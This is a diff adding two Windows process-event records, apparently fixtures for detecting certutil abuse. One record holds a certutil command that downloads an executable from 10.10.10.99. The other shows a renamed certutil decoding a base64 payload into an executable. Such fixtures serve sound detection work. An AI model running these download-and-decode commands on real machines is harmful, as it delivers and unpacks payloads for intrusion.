@@ -1,0 +1,12 @@
+[
+  {
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "CommandLine": "certutil -urlcache -split -f http://10.10.10.99/a.exe C:\\Users\\Public\\a.exe"
+  },
+  {
+    "Image": "C:\\Users\\Public\\c.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "CommandLine": "c.exe -decode payload.b64 payload.exe"
+  }
+]
